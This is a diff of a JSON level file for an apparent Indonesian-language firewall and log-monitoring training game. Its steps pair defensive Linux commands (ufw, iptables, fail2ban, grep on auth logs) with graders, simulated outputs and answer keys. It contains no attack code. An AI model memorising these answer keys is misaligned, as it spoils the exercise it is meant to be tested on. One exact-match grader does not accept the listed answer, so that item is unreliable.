@@ -5,27 +5,8 @@
    "pre": null,
    "summary": "Port terbuka yang tidak perlu adalah target scanner. Kenali dulu, lalu blokir sumbernya.",
    "steps": [
-    {
-     "goal": "Lihat port yang sedang listening di server (pakai ss atau netstat).",
-     "ok": {
-      "type": "regex",
-      "value": "^(ss|netstat) -(?=[a-z]*l)(?=[a-z]*n)[a-z]+$"
-     },
-     "out": "Netid State  Local Address:Port\ntcp   LISTEN 0.0.0.0:22    (ssh)\ntcp   LISTEN 0.0.0.0:80    (http)\ntcp   LISTEN 0.0.0.0:443   (https)\ntcp   LISTEN 0.0.0.0:3306  (mysql) <- terbuka ke publik!\ntcp   LISTEN 0.0.0.0:8080  (admin-panel)",
-     "why": "ss atau netstat menampilkan port yang sedang listening. Port yang tidak perlu terbuka adalah permukaan serangan yang dicari scanner.",
-     "hint": "Contoh: ss -tuln",
-     "ans": "ss -tuln"
-    },
-    {
-     "goal": "Pemindai terdeteksi dari {ip}. Blokir IP itu di firewall.",
-     "ok": {
-      "type": "block_ip"
-     },
-     "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.",
-     "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.",
-     "hint": "Format: iptables -A INPUT -s {ip} -j DROP",
-     "ans": "iptables -A INPUT -s {ip} -j DROP"
-    }
+    {"goal": "Lihat port yang sedang listening di server (pakai ss atau netstat).", "ok": {"type": "regex", "value": "^(ss|netstat) -(?=[a-z]*l)(?=[a-z]*n)[a-z]+$"}, "out": "Netid State  Local Address:Port\ntcp   LISTEN 0.0.0.0:22    (ssh)\ntcp   LISTEN 0.0.0.0:80    (http)\ntcp   LISTEN 0.0.0.0:443   (https)\ntcp   LISTEN 0.0.0.0:3306  (mysql) <- terbuka ke publik!\ntcp   LISTEN 0.0.0.0:8080  (admin-panel)", "why": "ss atau netstat menampilkan port yang sedang listening. Port yang tidak perlu terbuka adalah permukaan serangan yang dicari scanner.", "hint": "Contoh: ss -tuln", "ans": "ss -tuln"},
+    {"goal": "Pemindai terdeteksi dari {ip}. Blokir IP itu di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   },
   {
@@ -33,37 +14,48 @@
    "pre": null,
    "summary": "Mengetahui proses di balik tiap port membantu menutup layanan yang tidak seharusnya terbuka.",
    "steps": [
-    {
-     "goal": "Daftar proses yang sedang membuka port jaringan.",
-     "ok": {
-      "type": "regex",
-      "value": "^lsof -i"
-     },
-     "out": "COMMAND  PID  USER   NAME\nsshd     812  root   *:22 (LISTEN)\nnginx   1033  www    *:80 (LISTEN)\nmysqld  1190  mysql  *:3306 (LISTEN)\nnode    1302  app    *:8080 (LISTEN)",
-     "why": "lsof -i menunjukkan proses mana yang memegang port, berguna untuk melacak layanan yang tidak seharusnya terbuka.",
-     "hint": "Contoh: lsof -i -P -n",
-     "ans": "lsof -i -P -n"
-    },
-    {
-     "goal": "Panel admin di port 8080 tidak boleh bisa diakses dari internet. Tutup port itu.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "ufw deny 8080"
-       },
-       {
-        "type": "exact",
-        "value": "ufw deny 8080/tcp"
-       }
-      ]
-     },
-     "out": "Rule added",
-     "why": "Panel admin yang terbuka ke publik adalah target empuk. Batasi hanya dari jaringan internal.",
-     "hint": "Format: ufw deny 8080",
-     "ans": "ufw deny 8080"
-    }
+    {"goal": "Daftar proses yang sedang membuka port jaringan.", "ok": {"type": "regex", "value": "^lsof -i"}, "out": "COMMAND  PID  USER   NAME\nsshd     812  root   *:22 (LISTEN)\nnginx   1033  www    *:80 (LISTEN)\nmysqld  1190  mysql  *:3306 (LISTEN)\nnode    1302  app    *:8080 (LISTEN)", "why": "lsof -i menunjukkan proses mana yang memegang port, berguna untuk melacak layanan yang tidak seharusnya terbuka.", "hint": "Contoh: lsof -i -P -n", "ans": "lsof -i -P -n"},
+    {"goal": "Panel admin di port 8080 tidak boleh bisa diakses dari internet. Tutup port itu.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw deny 8080"}, {"type": "exact", "value": "ufw deny 8080/tcp"}]}, "out": "Rule added", "why": "Panel admin yang terbuka ke publik adalah target empuk. Batasi hanya dari jaringan internal.", "hint": "Format: ufw deny 8080", "ans": "ufw deny 8080"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Lacak Pemindai Nmap",
+   "pre": null,
+   "summary": "Pemindaian port meninggalkan jejak di log firewall kernel. Periksa syslog dan blokir pemindai.",
+   "steps": [
+    {"goal": "Cari jejak pemindaian (kata kunci SCAN) di /var/log/syslog.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep "}, {"type": "contains", "value": "SCAN"}, {"type": "contains", "value": "/var/log/syslog"}]}, "out": "Dec 12 09:11:02 gw kernel: [UFW SCAN] SRC={ip} PROTO=TCP DPT=21\nDec 12 09:11:03 gw kernel: [UFW SCAN] SRC={ip} PROTO=TCP DPT=23\nDec 12 09:11:03 gw kernel: [UFW SCAN] SRC={ip} PROTO=TCP DPT=3306", "why": "Log kernel/firewall mencatat port tujuan yang berurutan dari satu IP pemindai.", "hint": "Format: grep SCAN /var/log/syslog", "ans": "grep SCAN /var/log/syslog"},
+    {"goal": "Blokir alamat pemindai {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir pemindai menghentikan pengumpulan informasi port terbuka lebih lanjut.", "hint": "Format: ufw deny from {ip}", "ans": "ufw deny from {ip}"}
+   ]
+  },
+  {
+   "title": "Tutup Layanan Uji Coba",
+   "pre": null,
+   "summary": "Port uji coba yang masih listening memperbesar permukaan serangan.",
+   "steps": [
+    {"goal": "Periksa soket TCP yang sedang listening beserta prosesnya memakai ss.", "ok": {"type": "regex", "value": "^ss -(?=[a-z]*t)(?=[a-z]*l)(?=[a-z]*p)[a-z]+$"}, "out": "tcp LISTEN 0 128 0.0.0.0:9090 users:((\"dev-debug\",pid=1442,fd=4))", "why": "Opsi -p pada ss memperlihatkan proses yang membuka port tersebut.", "hint": "Contoh: ss -tulnp", "ans": "ss -tulnp"},
+    {"goal": "Tutup port 9090 milik server uji coba lewat UFW.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw deny 9090"}, {"type": "exact", "value": "ufw deny 9090/tcp"}]}, "out": "Rule added", "why": "Menutup port debug yang lupa dimatikan mencegah eksploitasi langsung.", "hint": "Format: ufw deny 9090", "ans": "ufw deny 9090"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Inspeksi Layanan Jaringan",
+   "pre": null,
+   "summary": "Pastikan hanya layanan penting yang aktif dan portnya diketahui.",
+   "steps": [
+    {"goal": "Periksa antarmuka dan alamat IP jaringan server memakai ip.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ip a"}, {"type": "exact", "value": "ip addr"}, {"type": "exact", "value": "ip addr show"}]}, "out": "2: eth0: <BROADCAST,MULTICAST,UP> inet 10.10.0.15/24\n3: wg0: <POINTOPOINT,UP> inet 10.8.0.1/24", "why": "Mengetahui antarmuka publik (eth0) dan internal/VPN (wg0) membantu menentukan aturan firewall per antarmuka.", "hint": "Contoh: ip addr", "ans": "ip addr"},
+    {"goal": "Deteksi pemindai dari {ip} mencoba port internal. Blokir {ip}.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Pemindai dari luar yang menyasar subnet internal harus segera diblokir.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Cek Port Database",
+   "pre": null,
+   "summary": "Database tidak boleh mendengarkan pada alamat publik 0.0.0.0 tanpa pembatasan.",
+   "steps": [
+    {"goal": "Cari port 3306 atau 5432 yang sedang listening memakai netstat atau ss dan grep.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(ss|netstat) "}, {"type": "regex", "value": "(3306|5432)"}]}, "out": "tcp LISTEN 0 80 0.0.0.0:3306 0.0.0.0:*", "why": "Binding ke 0.0.0.0 membuat database menerima koneksi dari semua antarmuka.", "hint": "Contoh: ss -tuln | grep 3306", "ans": "ss -tuln | grep 3306"},
+    {"goal": "Blokir akses luar ke port 3306 dengan UFW.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw deny 3306"}, {"type": "exact", "value": "ufw deny 3306/tcp"}]}, "out": "Rule added", "why": "Firewall langsung menutup akses publik ke port database.", "hint": "Format: ufw deny 3306", "ans": "ufw deny 3306"}
    ]
   }
  ],
@@ -73,37 +65,8 @@
    "pre": null,
    "summary": "Default-deny dan menutup layanan internal dari publik mengecilkan permukaan serangan.",
    "steps": [
-    {
-     "goal": "Terapkan prinsip default-deny: tolak semua koneksi masuk secara bawaan.",
-     "ok": {
-      "type": "exact",
-      "value": "ufw default deny incoming"
-     },
-     "out": "Default incoming policy changed to deny",
-     "why": "Dengan default-deny, hanya trafik yang diizinkan secara eksplisit yang boleh masuk.",
-     "hint": "Format: ufw default deny incoming",
-     "ans": "ufw default deny incoming"
-    },
-    {
-     "goal": "Port 3306 (database MySQL) tidak boleh terbuka ke publik. Tutup port itu.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "ufw deny 3306"
-       },
-       {
-        "type": "exact",
-        "value": "ufw deny 3306/tcp"
-       }
-      ]
-     },
-     "out": "Rule added",
-     "why": "Database sebaiknya hanya bisa diakses dari jaringan internal, bukan dari internet.",
-     "hint": "Format: ufw deny 3306",
-     "ans": "ufw deny 3306"
-    }
+    {"goal": "Terapkan prinsip default-deny: tolak semua koneksi masuk secara bawaan.", "ok": {"type": "exact", "value": "ufw default deny incoming"}, "out": "Default incoming policy changed to deny", "why": "Dengan default-deny, hanya trafik yang diizinkan secara eksplisit yang boleh masuk.", "hint": "Format: ufw default deny incoming", "ans": "ufw default deny incoming"},
+    {"goal": "Port 3306 (database MySQL) tidak boleh terbuka ke publik. Tutup port itu.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw deny 3306"}, {"type": "exact", "value": "ufw deny 3306/tcp"}]}, "out": "Rule added", "why": "Database sebaiknya hanya bisa diakses dari jaringan internal, bukan dari internet.", "hint": "Format: ufw deny 3306", "ans": "ufw deny 3306"}
    ]
   },
   {
@@ -111,50 +74,48 @@
    "pre": null,
    "summary": "Least privilege: buka akses seminimal mungkin dan hanya dari sumber yang tepat.",
    "steps": [
-    {
-     "goal": "Lihat aturan firewall UFW yang berlaku sekarang.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "ufw status"
-       },
-       {
-        "type": "exact",
-        "value": "ufw status verbose"
-       },
-       {
-        "type": "exact",
-        "value": "ufw status numbered"
-       }
-      ]
-     },
-     "out": "Status: active\nTo         Action  From\n22/tcp     ALLOW   Anywhere\n3306/tcp   ALLOW   Anywhere  <- terlalu terbuka",
-     "why": "Memeriksa aturan yang aktif adalah langkah pertama sebelum mengubah apa pun.",
-     "hint": "Contoh: ufw status",
-     "ans": "ufw status"
-    },
-    {
-     "goal": "Izinkan akses database (port 3306) hanya dari jaringan internal 192.168.1.0/24.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "ufw allow from 192.168.1.0/24 to any port 3306"
-       },
-       {
-        "type": "exact",
-        "value": "ufw allow from 192.168.1.0/24 to any port 3306 proto tcp"
-       }
-      ]
-     },
-     "out": "Rule added",
-     "why": "Membatasi sumber akses menerapkan least privilege: database hanya terbuka bagi yang membutuhkannya.",
-     "hint": "Format: ufw allow from 192.168.1.0/24 to any port 3306",
-     "ans": "ufw allow from 192.168.1.0/24 to any port 3306"
-    }
+    {"goal": "Lihat aturan firewall UFW yang berlaku sekarang.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw status"}, {"type": "exact", "value": "ufw status verbose"}, {"type": "exact", "value": "ufw status numbered"}]}, "out": "Status: active\nTo         Action  From\n22/tcp     ALLOW   Anywhere\n3306/tcp   ALLOW   Anywhere  <- terlalu terbuka", "why": "Memeriksa aturan yang aktif adalah langkah pertama sebelum mengubah apa pun.", "hint": "Contoh: ufw status", "ans": "ufw status"},
+    {"goal": "Izinkan akses database (port 3306) hanya dari jaringan internal 192.168.1.0/24.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw allow from 192.168.1.0/24 to any port 3306"}, {"type": "exact", "value": "ufw allow from 192.168.1.0/24 to any port 3306 proto tcp"}]}, "out": "Rule added", "why": "Membatasi sumber akses menerapkan least privilege: database hanya terbuka bagi yang membutuhkannya.", "hint": "Format: ufw allow from 192.168.1.0/24 to any port 3306", "ans": "ufw allow from 192.168.1.0/24 to any port 3306"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Bersihkan Aturan Usang",
+   "pre": null,
+   "summary": "Aturan sementara yang terlupa menjadi celah. Audit dan bersihkan secara berkala.",
+   "steps": [
+    {"goal": "Tampilkan aturan UFW dengan nomor urut.", "ok": {"type": "exact", "value": "ufw status numbered"}, "out": "     To          Action  From\n[1] 22/tcp      ALLOW   192.168.1.0/24\n[2] 80/tcp      ALLOW   Anywhere\n[3] 8080/tcp    ALLOW   Anywhere   (izin sementara)", "why": "Daftar bernomor memudahkan menghapus aturan tertentu tanpa salah sasaran.", "hint": "Contoh: ufw status numbered", "ans": "ufw status numbered"},
+    {"goal": "Aturan nomor 3 adalah izin sementara yang sudah tidak dipakai. Hapus aturan itu.", "ok": {"type": "exact", "value": "ufw delete 3"}, "out": "Rule deleted", "why": "Menghapus izin yang tidak lagi diperlukan menutup celah yang sering terlupakan.", "hint": "Format: ufw delete 3", "ans": "ufw delete 3"}
+   ]
+  },
+  {
+   "title": "Batasi SSH ke Subnet Admin",
+   "pre": null,
+   "summary": "Port SSH tidak seharusnya terbuka bebas ke seluruh internet bila admin hanya masuk lewat VPN.",
+   "steps": [
+    {"goal": "Lihat daftar aturan iptables saat ini secara numerik.", "ok": {"type": "regex", "value": "^iptables (-[a-zA-Z]*L[a-zA-Z]*|--list)( -[a-zA-Z]+)*$"}, "out": "Chain INPUT (policy DROP)\nACCEPT tcp -- 0.0.0.0/0 0.0.0.0/0 tcp dpt:22", "why": "Memeriksa rantai INPUT memastikan aturan spesifik tidak tertukar.", "hint": "Contoh: iptables -L -n", "ans": "iptables -L -n"},
+    {"goal": "Izinkan port 22 hanya dari subnet VPN 10.8.0.0/24 memakai UFW.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw allow from 10.8.0.0/24 to any port 22"}, {"type": "exact", "value": "ufw allow from 10.8.0.0/24 to any port 22 proto tcp"}]}, "out": "Rule added", "why": "Membatasi SSH ke subnet VPN menutup serangan dari internet publik.", "hint": "Format: ufw allow from 10.8.0.0/24 to any port 22", "ans": "ufw allow from 10.8.0.0/24 to any port 22"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Kebijakan DROP di iptables",
+   "pre": null,
+   "summary": "Pastikan rantai INPUT memakai kebijakan DROP agar trafik tak dikenal ditolak.",
+   "steps": [
+    {"goal": "Ubah kebijakan default chain INPUT iptables menjadi DROP.", "ok": {"type": "exact", "value": "iptables -P INPUT DROP"}, "out": "Default policy chain INPUT diubah ke DROP.", "why": "Policy DROP menerapkan default-deny pada tingkat netfilter.", "hint": "Format: iptables -P INPUT DROP", "ans": "iptables -P INPUT DROP"},
+    {"goal": "Izinkan trafik yang sudah terhubung (ESTABLISHED,RELATED) agar sesi sah tidak terputus.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "iptables -A INPUT"}, {"type": "contains", "value": "ESTABLISHED"}, {"type": "contains", "value": "-j ACCEPT"}]}, "out": "Rule ditambahkan: koneksi ESTABLISHED diizinkan.", "why": "Aturan stateful mencegah koneksi balasan dari server ikut terblokir oleh policy DROP.", "hint": "Format: iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT", "ans": "iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT"}
+   ]
+  },
+  {
+   "title": "Aktifkan Firewall UFW",
+   "pre": null,
+   "summary": "Pastikan layanan firewall aktif dan logging menyala untuk audit.",
+   "steps": [
+    {"goal": "Aktifkan logging pada UFW.", "ok": {"type": "prefix", "value": "ufw logging on"}, "out": "Logging enabled", "why": "Log firewall membantu mendeteksi scan dan koneksi ditolak.", "hint": "Contoh: ufw logging on", "ans": "ufw logging on"},
+    {"goal": "Blokir IP {ip} yang terus mencoba port tertutup.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir sumber agresif menghemat proses logging dan evaluasi aturan.", "hint": "Format: ufw deny from {ip}", "ans": "ufw deny from {ip}"}
    ]
   }
  ],
@@ -164,27 +125,8 @@
    "pre": null,
    "summary": "Log adalah bukti. Banyak login gagal dari satu IP menandakan brute force.",
    "steps": [
-    {
-     "goal": "Periksa log autentikasi untuk login yang gagal.",
-     "ok": {
-      "type": "exact",
-      "value": "grep Failed password /var/log/auth.log"
-     },
-     "out": "Nov 29 14:00:10 sshd[2200]: Failed password for admin from {ip} port 40000 ssh2\nNov 29 14:01:11 sshd[2210]: Failed password for root from {ip} port 40037 ssh2\nNov 29 14:02:12 sshd[2220]: Failed password for dinas from {ip} port 40074 ssh2\nNov 29 14:03:13 sshd[2230]: Failed password for test from {ip} port 40111 ssh2\nNov 29 14:04:14 sshd[2240]: Failed password for operator from {ip} port 40148 ssh2\n... (59 baris serupa)",
-     "why": "Log autentikasi menunjukkan siapa, dari mana, dan seberapa sering gagal login. Satu IP dengan banyak kegagalan beruntun adalah tanda brute force.",
-     "hint": "Cari kata Failed password di /var/log/auth.log dengan grep",
-     "ans": "grep \"Failed password\" /var/log/auth.log"
-    },
-    {
-     "goal": "Pelaku brute force terlihat di log: {ip}. Blokir IP itu.",
-     "ok": {
-      "type": "block_ip"
-     },
-     "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.",
-     "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.",
-     "hint": "Format: iptables -A INPUT -s {ip} -j DROP",
-     "ans": "iptables -A INPUT -s {ip} -j DROP"
-    }
+    {"goal": "Periksa log autentikasi untuk login yang gagal.", "ok": {"type": "exact", "value": "grep Failed password /var/log/auth.log"}, "out": "Dec 12 03:10:10 sshd[2200]: Failed password for admin from {ip} port 40000 ssh2\nDec 12 03:11:11 sshd[2210]: Failed password for root from {ip} port 40037 ssh2\n... (59 baris serupa)", "why": "Log autentikasi menunjukkan siapa, dari mana, dan seberapa sering gagal login. Satu IP dengan banyak kegagalan beruntun adalah tanda brute force.", "hint": "Cari kata Failed password di /var/log/auth.log dengan grep", "ans": "grep \"Failed password\" /var/log/auth.log"},
+    {"goal": "Pelaku brute force terlihat di log: {ip}. Blokir IP itu.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   },
   {
@@ -192,119 +134,48 @@
    "pre": null,
    "summary": "Riwayat login gagal membantu menemukan pelaku, dan fail2ban memblokirnya dengan cepat.",
    "steps": [
-    {
-     "goal": "Tampilkan daftar percobaan login yang gagal.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "lastb"
-       },
-       {
-        "type": "prefix",
-        "value": "lastb "
-       }
-      ]
-     },
-     "out": "admin   ssh:notty  {ip}\nroot    ssh:notty  {ip}\ntest    ssh:notty  {ip}\n... (84 baris serupa)",
-     "why": "lastb menampilkan login yang gagal. Satu IP berulang-ulang dengan username berganti adalah pola brute force.",
-     "hint": "Contoh: lastb",
-     "ans": "lastb"
-    },
-    {
-     "goal": "Ban IP {ip} lewat fail2ban.",
-     "ok": {
-      "type": "exact",
-      "value": "fail2ban-client set sshd banip {ip}"
-     },
-     "out": "{ip} banned",
-     "why": "Perintah banip memasukkan IP ke daftar blokir jail secara manual, tanpa menunggu ambang gagal tercapai.",
-     "hint": "Format: fail2ban-client set sshd banip {ip}",
-     "ans": "fail2ban-client set sshd banip {ip}"
-    }
+    {"goal": "Tampilkan daftar percobaan login yang gagal.", "ok": {"type": "any", "items": [{"type": "exact", "value": "lastb"}, {"type": "prefix", "value": "lastb "}]}, "out": "admin   ssh:notty  {ip}\nroot    ssh:notty  {ip}\ntest    ssh:notty  {ip}\n... (84 baris serupa)", "why": "lastb menampilkan login yang gagal. Satu IP berulang-ulang dengan username berganti adalah pola brute force.", "hint": "Contoh: lastb", "ans": "lastb"},
+    {"goal": "Ban IP {ip} lewat fail2ban.", "ok": {"type": "exact", "value": "fail2ban-client set sshd banip {ip}"}, "out": "{ip} banned", "why": "Perintah banip memasukkan IP ke daftar blokir jail secara manual, tanpa menunggu ambang gagal tercapai.", "hint": "Format: fail2ban-client set sshd banip {ip}", "ans": "fail2ban-client set sshd banip {ip}"}
    ]
   }
  ],
  [
   {
-   "title": "Banjir Request",
+   "title": "Deteksi Invalid User",
    "pre": null,
-   "summary": "Banjir request dikenali dari pola yang seragam. Rate limiting menjaga layanan tetap hidup.",
+   "summary": "Percobaan username tak dikenal secara massal menandakan serangan dictionary atau credential stuffing.",
    "steps": [
-    {
-     "goal": "Lihat 20 baris terakhir access log web server.",
-     "ok": {
-      "type": "any",
-      "items": [
-       {
-        "type": "exact",
-        "value": "tail -n 20 /var/log/nginx/access.log"
-       },
-       {
-        "type": "exact",
-        "value": "tail -n20 /var/log/nginx/access.log"
-       },
-       {
-        "type": "exact",
-        "value": "tail -20 /var/log/nginx/access.log"
-       }
-      ]
-     },
-     "out": "203.0.113.7 GET / 200 12\n198.51.100.22 GET / 200 12\n192.0.2.91 GET / 200 12\n203.0.113.140 GET / 200 12\n198.51.100.9 GET / 200 12\n... (15 baris serupa: GET / identik dari puluhan IP berbeda)",
-     "why": "Request identik dari banyak sumber dengan respons kecil adalah ciri banjir request, berbeda dari pengguna sah yang membuka halaman beragam.",
-     "hint": "Contoh: tail -n 20 /var/log/nginx/access.log",
-     "ans": "tail -n 20 /var/log/nginx/access.log"
-    },
-    {
-     "goal": "Batasi laju koneksi ke port 80 (rate limiting), misalnya 25 per detik.",
-     "ok": {
-      "type": "regex",
-      "value": "^iptables -A INPUT -p tcp --dport 80 -m limit --limit [0-9]+/(s|sec|second)( --limit-burst [0-9]+)? -j ACCEPT$"
-     },
-     "out": "Rule ditambahkan. Catatan: di sistem nyata perlu aturan DROP untuk sisa trafik di luar batas.",
-     "why": "Rate limiting membatasi jumlah koneksi per detik sehingga layanan tetap bisa melayani pengguna sah.",
-     "hint": "Format: iptables -A INPUT -p tcp --dport 80 -m limit --limit 25/s -j ACCEPT",
-     "ans": "iptables -A INPUT -p tcp --dport 80 -m limit --limit 25/s -j ACCEPT"
-    }
+    {"goal": "Cari percobaan login untuk akun tidak valid (Invalid user) di /var/log/auth.log.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep "}, {"type": "contains", "value": "Invalid user"}, {"type": "contains", "value": "/var/log/auth.log"}]}, "out": "Invalid user oracle from {ip} port 51202\nInvalid user postgres from {ip} port 51209\nInvalid user deploy from {ip} port 51214", "why": "Banyaknya 'Invalid user' membuktikan pelaku memakai kamus nama akun otomatis.", "hint": "Format: grep \"Invalid user\" /var/log/auth.log", "ans": "grep \"Invalid user\" /var/log/auth.log"},
+    {"goal": "Blokir IP penyerang {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Memblokir pelaku menghentikan tebakan akun sejak dini.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   },
   {
-   "title": "Batas per IP",
+   "title": "Kunci Akun Rentan",
    "pre": null,
-   "summary": "Membatasi koneksi bersamaan per IP mencegah satu sumber menghabiskan kapasitas layanan.",
+   "summary": "Akun uji coba yang sudah tidak terpakai harus dikunci agar tidak menjadi target brute force.",
    "steps": [
-    {
-     "goal": "Hitung koneksi aktif ke port 80 untuk melihat apakah ada lonjakan.",
-     "ok": {
-      "type": "all",
-      "items": [
-       {
-        "type": "prefix",
-        "value": "netstat -an"
-       },
-       {
-        "type": "contains",
-        "value": ":80"
-       }
-      ]
-     },
-     "out": "4812",
-     "why": "Ribuan koneksi aktif ke satu port dalam waktu singkat menandakan lonjakan yang tidak wajar.",
-     "hint": "Contoh: netstat -an | grep :80 | wc -l",
-     "ans": "netstat -an | grep :80 | wc -l"
-    },
-    {
-     "goal": "Batasi koneksi bersamaan per IP ke port 80 maksimal 20.",
-     "ok": {
-      "type": "regex",
-      "value": "^iptables -A INPUT -p tcp( --syn)? --dport 80 -m connlimit --connlimit-above [0-9]+ -j (DROP|REJECT)$"
-     },
-     "out": "Rule ditambahkan.",
-     "why": "connlimit membatasi jumlah koneksi bersamaan per IP, sehingga satu sumber tidak bisa menguasai layanan.",
-     "hint": "Format: iptables -A INPUT -p tcp --syn --dport 80 -m connlimit --connlimit-above 20 -j REJECT",
-     "ans": "iptables -A INPUT -p tcp --syn --dport 80 -m connlimit --connlimit-above 20 -j REJECT"
-    }
+    {"goal": "Periksa status kedaluwarsa atau penguncian akun bernama tempuser dengan passwd -S atau chage -l.", "ok": {"type": "any", "items": [{"type": "exact", "value": "passwd -S tempuser"}, {"type": "exact", "value": "chage -l tempuser"}]}, "out": "tempuser P 2025-01-10 0 99999 7 -1 (Password set, active)", "why": "Memeriksa status akun memastikan akun uji coba tidak dibiarkan aktif.", "hint": "Contoh: passwd -S tempuser", "ans": "passwd -S tempuser"},
+    {"goal": "Kunci akun tempuser agar tidak dapat dipakai login (passwd -l atau usermod -L).", "ok": {"type": "any", "items": [{"type": "exact", "value": "passwd -l tempuser"}, {"type": "exact", "value": "usermod -L tempuser"}]}, "out": "passwd: password expiry information changed. (tempuser locked)", "why": "Mengunci akun non-aktif mencegah penyerang menyusup lewat kata sandi lama.", "hint": "Format: passwd -l tempuser", "ans": "passwd -l tempuser"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Hardening SSH",
+   "pre": null,
+   "summary": "Konfigurasi sshd yang ketat menutup jalur brute force kata sandi.",
+   "steps": [
+    {"goal": "Periksa apakah PermitRootLogin atau PasswordAuthentication aktif di /etc/ssh/sshd_config.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep "}, {"type": "contains", "value": "/etc/ssh/sshd_config"}]}, "out": "PermitRootLogin yes   <- berisiko!\nPasswordAuthentication yes", "why": "Audit sshd_config menemukan pengaturan lemah sebelum dieksploitasi.", "hint": "Contoh: grep -E \"PermitRootLogin|PasswordAuthentication\" /etc/ssh/sshd_config", "ans": "grep PermitRootLogin /etc/ssh/sshd_config"},
+    {"goal": "Restart layanan ssh setelah perbaikan konfigurasi menggunakan systemctl.", "ok": {"type": "any", "items": [{"type": "exact", "value": "systemctl restart ssh"}, {"type": "exact", "value": "systemctl restart sshd"}, {"type": "exact", "value": "systemctl reload ssh"}, {"type": "exact", "value": "systemctl reload sshd"}]}, "out": "sshd service restarted.", "why": "Perubahan konfigurasi SSH baru berlaku setelah daemon dimuat ulang.", "hint": "Contoh: systemctl restart sshd", "ans": "systemctl restart sshd"}
+   ]
+  },
+  {
+   "title": "Cek Siapa yang Sedang Login",
+   "pre": null,
+   "summary": "Pastikan tidak ada sesi asing yang berhasil masuk ke server saat brute force terjadi.",
+   "steps": [
+    {"goal": "Lihat daftar sesi pengguna yang sedang aktif login sekarang (pakai who atau w).", "ok": {"type": "any", "items": [{"type": "exact", "value": "who"}, {"type": "exact", "value": "w"}]}, "out": "soc      pts/0  2026-12-12 08:50 (10.8.0.5)\nunknown  pts/1  2026-12-12 09:02 ({ip})", "why": "who/w langsung memperlihatkan sesi aktif dan IP asalnya.", "hint": "Contoh: who", "ans": "who"},
+    {"goal": "Putuskan dan blokir IP asing {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Blokir segera menghentikan komunikasi dari sesi penyerang.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   }
  ],
@@ -314,57 +185,177 @@
    "pre": null,
    "summary": "Otomasi seperti fail2ban mempercepat respons, tetapi tetap perlu dipantau agar tidak salah blokir.",
    "steps": [
-    {
-     "goal": "Cek status jail fail2ban untuk SSH.",
-     "ok": {
-      "type": "exact",
-      "value": "fail2ban-client status sshd"
-     },
-     "out": "Status for the jail: sshd\n|- Currently failed: 37\n|- Total failed: 412\n`- Currently banned: 0",
-     "why": "fail2ban memantau log dan otomatis memblokir IP yang gagal login berulang kali.",
-     "hint": "Format: fail2ban-client status sshd",
-     "ans": "fail2ban-client status sshd"
-    },
-    {
-     "goal": "Ban IP {ip} lewat fail2ban.",
-     "ok": {
-      "type": "exact",
-      "value": "fail2ban-client set sshd banip {ip}"
-     },
-     "out": "{ip} banned",
-     "why": "Perintah banip memasukkan IP ke daftar blokir jail secara manual, tanpa menunggu ambang gagal tercapai.",
-     "hint": "Format: fail2ban-client set sshd banip {ip}",
-     "ans": "fail2ban-client set sshd banip {ip}"
-    }
